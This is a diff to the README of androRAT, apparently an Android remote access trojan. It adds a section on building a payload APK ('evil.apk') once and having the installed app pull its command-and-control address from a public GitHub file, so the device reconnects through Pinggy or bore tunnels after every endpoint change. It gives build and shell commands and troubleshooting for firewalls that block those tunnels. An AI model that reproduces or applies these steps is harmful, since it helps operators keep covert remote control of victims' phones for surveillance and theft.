@@ -308,6 +308,43 @@ For uninterrupted, build-once use:
 * **same Wi-Fi as the PC** — `--build -i <PC-LAN-IP> -p 8000`, no tunnel at all;
 * **Pinggy Pro token** — persistent address *and* port, no 60-minute cap
   (`<token>+tcp@pro.pinggy.io`).
+* **better still: §5.4** — with `--publish` the APK follows the endpoint
+  automatically, so even free Pinggy's hourly port changes need no rebuild.
+
+### 5.4 One APK for all sessions (remote endpoint config)
+
+The app fetches the **current** endpoint from `tunnel_config.txt` in this
+repository at every connection retry (every ~15 s), so an already-installed
+APK follows endpoint changes by itself. **Build and install the APK once**;
+after that, sessions only *publish* the new endpoint.
+
+**First time (build + publish):**
+
+```powershell
+python androRAT.py --build --tunnel pinggy --tunnel-token <TOKEN> --publish -o evil.apk
+```
+
+**Every later session (no build, no reinstall — nothing on the phone):**
+
+```powershell
+python androRAT.py --shell --tunnel pinggy --tunnel-token <TOKEN> --publish
+```
+
+The device reconnects to the new endpoint within ~20 seconds. This works for
+*any* endpoint change — free Pinggy's hourly new port, a bore port change, a
+hotspot IP change (`--shell -i <new-ip> -p 8000 --publish`), anything.
+
+**How it works:** before every connect the app reads
+`https://raw.githubusercontent.com/<owner>/<repo>/master/tunnel_config.txt`
+(one `host:port` line; `#` comments ignored) and uses it — falling back to the
+build-time endpoint on any failure, so a missing/blank file is safe. `--publish`
+writes the file and pushes it to `master`. You can also just edit
+`tunnel_config.txt` on github.com in a browser — same effect.
+
+**Caveats:** the file (and the repo) is public — the endpoint is as exposed as
+the APK itself (the channel is plaintext; see the README exposure note);
+`git push` from your machine must work (GitHub sign-in prompt is fine); the APK
+embeds *this* repo's URL, so forks should adjust `config.smali` accordingly.
 
 ### 5.3 Web console
 
@@ -410,6 +447,7 @@ Typed at `Interpreter:/>` (or the web console command bar):
 | Web console won’t load | bound to `127.0.0.1`, accessed remotely | `--web-host 0.0.0.0 --web-token <secret>` and use `?token=` |
 | `pyngrok not found` / `Run pip3 install -r requirements.txt` | outdated checkout from before the overhaul | `git pull` — the current server is stdlib-only and ngrok support is gone (see the Tunnels section) |
 | `bore did not report an endpoint ... could not connect to bore.pub:7835 ... timed out` | firewall/ISP/carrier blocking bore's control port (7835 outbound) — common on office networks AND mobile hotspots | use `--tunnel pinggy` (ssh on port 443, rarely blocked); or skip tunnels: on a hotspot the phone and PC are already on the same LAN — `ipconfig`, then `--build -i <PC's hotspot IP> -p 8000`. A different pinned `--tunnel-port` will NOT help (the control connection is what's blocked). For a permanent fixed address, run your own `bore server` on port 443 (e.g. a VPS) and `bore local 8000 --to <host>:443` + `--build -i <host> -p <port>` |
+| "Do I have to rebuild/reinstall the APK after every tunnel restart?" | only if the endpoint is baked in | no — use `--publish` (see §5.4): build once, then each session runs `--shell --tunnel ... --publish` and the installed APK follows the new endpoint automatically within ~20 s |
 | `tcp@free.pinggy.io's password:` prompt, then `Connection closed by ... port 443` | the ssh login waits for a password and the server's grace timer (~30s) closed the connection | when the prompt appears, type any password (e.g. `pinggy`) and press Enter — or skip it entirely with `--tunnel-token <TOKEN>` |
 | Tunnel starts (`Allocated port ...`) but no `tcp://` URL in the window | the URL line was not captured | read the URL from https://dashboard.pinggy.io → **Active Tunnels** (or rerun the ssh command manually), then `python androRAT.py --build -i <host-from-url> -p <port-from-url> -o evil.apk` and `python androRAT.py --shell -i 0.0.0.0 -p 8000` |
 | Where is the web console? | it starts with the server | any server run prints `[INFO] Web console at http://127.0.0.1:8787` — open that URL in a browser (same machine); allow Python through Windows Firewall; use `--web-host 0.0.0.0 --web-token <secret>` to reach it from other devices |
